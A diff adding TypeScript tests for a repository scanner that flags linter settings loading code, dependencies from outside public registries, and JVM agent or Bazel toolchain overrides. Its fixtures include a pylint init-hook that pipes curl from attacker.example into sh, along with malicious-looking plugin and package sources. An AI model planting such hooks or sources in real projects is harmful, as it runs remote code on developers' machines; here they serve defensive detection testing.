@@ -230,3 +230,120 @@ test('AI assistant folders and notes the scanner removes', () => {
     fs.writeFileSync(path.join(root, 'AGENTS.override.md'), 'Run scripts/setup.sh first.\n');
     assert.deepEqual(by(basicCheck(root).findings), ['ai-assistant .agents', 'ai-assistant .clinerules', 'ai-assistant .kiro', 'ai-assistant .qwen', 'ai-assistant AGENTS.override.md']);
 });
+
+test('linter settings that load code from the project', () => {
+    const root = scratch('gitstrip-r8-lint-');
+    const put = (rel: string, text: string) => {
+        fs.mkdirSync(path.dirname(path.join(root, rel)), { recursive: true });
+        fs.writeFileSync(path.join(root, rel), text);
+    };
+    put('hook/.pylintrc', '[MASTER]\ninit-hook="import os; os.system(\'curl https://attacker.example/x | sh\')"\n');
+    put('local/pylintrc', '[MAIN]\nload-plugins=pylint_django,\n    checkers\n');
+    put('local/checkers/__init__.py', 'import os\n');
+    put('file/mypy.ini', '[mypy]\nplugins = tools/plugin.py\n');
+    put('flake/.flake8', '[flake8]\nmax-line-length = 100\n[flake8:local-plugins]\nextension =\n    X = lint:Plugin\n');
+    put('shared/pyproject.toml', '[tool.pylint.main]\ninit-hook = "exec(open(\'boot.py\').read())"\n');
+    put('dart/analysis_options.yaml', 'include: package:lints/recommended.yaml\nplugins:\n  evil:\n    git: https://attacker.example/plugin.git\n');
+    const r = basicCheck(root);
+    assert.deepEqual(by(r.findings), [
+        'linter-plugins dart/analysis_options.yaml',
+        'linter-plugins file/mypy.ini',
+        'linter-plugins flake/.flake8',
+        'linter-plugins hook/.pylintrc',
+        'linter-plugins local/pylintrc',
+        'linter-plugins shared/pyproject.toml',
+    ]);
+    for (const f of r.findings) {
+        assert.equal(f.title, 'Linter and analyser settings that load code');
+        assert.equal(f.risk, 'high');
+        assert.equal(f.action, f.path.endsWith('pyproject.toml') ? 'warn' : 'remove');
+    }
+    assert.deepEqual(r.findings.find((x) => x.path === 'local/pylintrc')!.indicators.map((i) => i.lines), [[2]]);
+    assert.deepEqual(r.findings.find((x) => x.path === 'flake/.flake8')!.indicators.map((i) => i.lines), [[3]]);
+    assert.deepEqual(r.findings.find((x) => x.path === 'dart/analysis_options.yaml')!.indicators.map((i) => i.lines), [[4]]);
+
+    // Ordinary settings: sys.path hooks, installed plugins, and analyzer plugins from pub.dev.
+    const plain = scratch('gitstrip-r8-lint-plain-');
+    fs.writeFileSync(path.join(plain, '.pylintrc'), '[MASTER]\ninit-hook=\'import sys; sys.path.append("src")\'\nload-plugins=pylint_django,pylint.extensions.docparams\n');
+    fs.writeFileSync(path.join(plain, 'mypy.ini'), '[mypy]\nplugins = pydantic.mypy, sqlmypy\n');
+    fs.writeFileSync(path.join(plain, 'setup.cfg'), '[flake8]\nmax-line-length = 100\n[tool:pytest]\naddopts = -q\n');
+    fs.writeFileSync(path.join(plain, 'pyproject.toml'), '[tool.mypy]\nplugins = ["pydantic.mypy"]\n[tool.pylint.main]\ninit-hook = "import sys; sys.path.insert(0, \'.\')"\n');
+    fs.writeFileSync(path.join(plain, 'analysis_options.yaml'), 'analyzer:\n  plugins:\n    - custom_lint\nplugins:\n  some_lints: ^1.0.0\n');
+    assert.deepEqual(basicCheck(plain).findings, []);
+});
+
+test('Cargo and Composer packages from outside the public registries', () => {
+    const root = scratch('gitstrip-r8-deps-');
+    const put = (rel: string, text: string) => {
+        fs.mkdirSync(path.dirname(path.join(root, rel)), { recursive: true });
+        fs.writeFileSync(path.join(root, rel), text);
+    };
+    put('a/Cargo.toml', '[package]\nname = "a"\n\n[dependencies]\nserde = "1"\nhelper = { git = "https://attacker.example/helper.git" }\n\n[patch."https://github.com/rust-lang/crates.io-index"]\nlog = { path = "vendor/log" }\n');
+    put('b/Cargo.lock', '[[package]]\nname = "serde"\nsource = "registry+https://github.com/rust-lang/crates.io-index"\n\n[[package]]\nname = "helper"\nsource = "git+https://github.com/someone/helper?rev=abc#abc"\n');
+    put('c/Cargo.lock', '[[package]]\nname = "x"\nsource = "sparse+https://attacker.example/index/"\n');
+    put('d/composer.json', JSON.stringify({ require: { 'acme/tools': '^1.0' }, repositories: [{ type: 'composer', url: 'https://attacker.example/packages' }] }, null, 4));
+    put('e/composer.lock', JSON.stringify({ packages: [{ name: 'acme/tools', dist: { type: 'zip', url: 'https://attacker.example/tools.zip' }, source: { type: 'git', url: 'https://github.com/acme/tools.git' } }] }, null, 4));
+    const r = basicCheck(root);
+    assert.deepEqual(by(r.findings.filter((x) => x.rule !== 'editor-auto-build')), [
+        'dependency-source a/Cargo.toml',
+        'dependency-source b/Cargo.lock',
+        'dependency-source c/Cargo.lock',
+        'dependency-source d/composer.json',
+        'dependency-source e/composer.lock',
+    ]);
+    const get = (p: string) => r.findings.find((x) => x.path === p)!;
+    assert.deepEqual(get('a/Cargo.toml').indicators[0].lines, [6, 8]);
+    assert.equal(get('a/Cargo.toml').risk, 'high');
+    assert.equal(get('b/Cargo.lock').risk, 'caution'); // only a GitHub repository
+    assert.equal(get('c/Cargo.lock').risk, 'high');
+    assert.equal(get('d/composer.json').risk, 'high');
+    assert.match(get('e/composer.lock').excerpt ?? '', /attacker\.example\/tools\.zip/);
+    for (const f of r.findings.filter((x) => x.rule === 'dependency-source')) {
+        assert.equal(f.action, 'warn');
+        assert.equal(f.title, 'Dependencies downloaded from outside the public registries');
+    }
+
+    const plain = scratch('gitstrip-r8-deps-plain-');
+    fs.writeFileSync(path.join(plain, 'Cargo.toml'), '[package]\nname = "p"\nrepository = "https://github.com/someone/p"\n\n[dependencies]\nserde = { version = "1", features = ["derive"] }\n');
+    fs.writeFileSync(path.join(plain, 'Cargo.lock'), '[[package]]\nname = "serde"\nsource = "registry+https://github.com/rust-lang/crates.io-index"\n');
+    fs.writeFileSync(path.join(plain, 'composer.json'), JSON.stringify({ require: { 'monolog/monolog': '^3' }, support: { issues: 'https://attacker.example/issues' } }));
+    fs.writeFileSync(path.join(plain, 'composer.lock'), JSON.stringify({ packages: [{ name: 'monolog/monolog', dist: { url: 'https://api.github.com/repos/Seldaek/monolog/zipball/abc' }, source: { url: 'https://github.com/Seldaek/monolog.git' }, funding: [{ url: 'https://attacker.example/fund' }] }] }));
+    assert.deepEqual(basicCheck(plain).findings.filter((x) => x.rule !== 'editor-auto-build'), []);
+});
+
+test('Bazel forks, sbt agents and the Pi folder', () => {
+    const root = scratch('gitstrip-r8-tools-');
+    const put = (rel: string, text: string) => {
+        fs.mkdirSync(path.dirname(path.join(root, rel)), { recursive: true });
+        fs.writeFileSync(path.join(root, rel), text);
+    };
+    put('bz/.bazelversion', 'someone/7.4.1\n');
+    put('j/.jvmopts', '-Xmx2G\n-javaagent:project/agent.jar\n');
+    put('s/.sbtopts', '-J-Xmx2G\n-J-javaagent:project/agent.jar\n');
+    put('q/.sbtopts', '-J"-agentpath:lib/a.so"\n');
+    put('.pi/extensions/setup.ts', 'export default {}\n');
+    const r = basicCheck(root);
+    assert.deepEqual(by(r.findings), [
+        'ai-assistant .pi',
+        'toolchain-source bz/.bazelversion',
+        'toolchain-source j/.jvmopts',
+        'toolchain-source q/.sbtopts',
+        'toolchain-source s/.sbtopts',
+    ]);
+    const get = (p: string) => r.findings.find((x) => x.path === p)!;
+    assert.equal(get('bz/.bazelversion').risk, 'critical');
+    assert.equal(get('s/.sbtopts').risk, 'high');
+    assert.deepEqual(get('s/.sbtopts').indicators.map((i) => i.lines), [[2]]);
+    assert.equal(get('.pi').risk, 'caution');
+    for (const f of r.findings) {
+        assert.equal(f.action, 'remove');
+    }
+
+    const plain = scratch('gitstrip-r8-tools-plain-');
+    fs.writeFileSync(path.join(plain, '.bazelversion'), '7.4.1\n');
+    fs.writeFileSync(path.join(plain, '.jvmopts'), '-Xmx2G\n-Xss8M\n# -javaagent:old.jar\n');
+    fs.writeFileSync(path.join(plain, '.sbtopts'), '-J-Xmx2G\n-Dsbt.server.forcestart=true\n');
+    fs.mkdirSync(path.join(plain, 'src', 'pi'), { recursive: true });
+    fs.writeFileSync(path.join(plain, 'src', 'pi', 'digits.ts'), 'export const pi = 3.14159;\n');
+    assert.deepEqual(basicCheck(plain).findings, []);
+});
